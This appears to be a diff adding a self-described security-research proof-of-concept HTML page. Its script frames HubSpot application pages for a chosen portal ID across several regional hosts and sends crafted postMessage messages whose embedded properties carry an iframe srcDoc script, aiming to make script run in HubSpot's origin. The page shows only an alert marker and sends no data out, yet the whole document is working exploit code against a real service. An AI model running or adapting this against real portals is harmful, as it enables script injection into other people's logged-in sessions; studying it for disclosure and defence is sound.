@@ -1,0 +1,24 @@
+<!doctype html><html lang="en"><meta charset="utf-8"><meta name="robots" content="noindex,nofollow"><meta name="viewport" content="width=device-width">
+<title>Embed test</title><style>body{font:16px system-ui;margin:24px;max-width:960px}iframe{width:100%;height:420px;border:1px solid #999}pre{background:#f3f3f3;padding:12px;white-space:pre-wrap}</style>
+<h1>Security research test page (unrelated website)</h1>
+<p>Shows a marker only. It reads no data and sends nothing anywhere. Use your own test portal.</p>
+<form>Portal ID <input name="portal" inputmode="numeric" required> <button>Run</button></form><pre id="log"></pre>
+<script>
+// ?portal=ID  [&host=app-eu1.hubspot.com]  [&mode=control]
+const q=new URLSearchParams(location.search),portal=q.get('portal')||'',log=m=>document.getElementById('log').textContent+=m+'\n';
+const all=['app-eu1','app','app-na2','app-na3','app-ap1'].map(x=>x+'.hubspot.com'),want=q.get('host');
+const hosts=want?all.filter(h=>h===want):all;
+const evil=`<script>top.postMessage({poc04:origin},'*')<\/script>`;
+const props=q.get('mode')==='control'?{use:'primary'}:{as:'iframe',srcDoc:evil,style:{width:'300px',height:'80px'}};
+let f,O,ack,ran=false;
+addEventListener('message',e=>{if(!f)return;
+ if(e.data&&e.data.poc04&&e.origin===O||e.data&&e.data.poc04===O){if(!ran){ran=true;log('SCRIPT RAN ON '+O);setTimeout(()=>alert('Script running on '+O),50)}return}
+ if(e.source===f.contentWindow&&e.origin===O&&e.data&&e.data.format==='__hs-ifr'){log(O+': '+e.data.payload.type);if(e.data.payload.type==='SYNC_ACK')ack=true}});
+const wait=ms=>new Promise(r=>setTimeout(r,ms));
+async function run(){for(const h of hosts){O='https://'+h;ack=false;if(f)f.remove();f=document.createElement('iframe');
+ f.src=`${O}/customer-data-properties-ui/${portal}/0-1/hs_note_body/layer`;document.body.append(f);log('Trying '+h);
+ for(let i=0;i<(ack?60:30)&&!ran;i++){await wait(400);if(!ack)try{f.contentWindow.postMessage({format:'__hs-ifr',v:1,id:'s1',to:'e1',from:'HOST',payload:{type:'SYNC',embedId:'e1',group:'iframeable',name:'poc',appData:{info:{},name:'poc',url:''},embeddedProps:{title:'PoC',show:true,width:600,defaultValue:'',actionButtons:[{name:'x',label:'',props}]}}},O)}catch(_){}}
+ if(ran||ack)break}
+ if(!ran)log(ack?'Page answered, no script ran.':'No answer. "Refused to connect" means HubSpot sent the frame to its login page: sign in to this portal in this browser and allow third-party cookies.')}
+if(/^\d{1,15}$/.test(portal)){document.querySelector('input').value=portal;run()}
+</script></html>
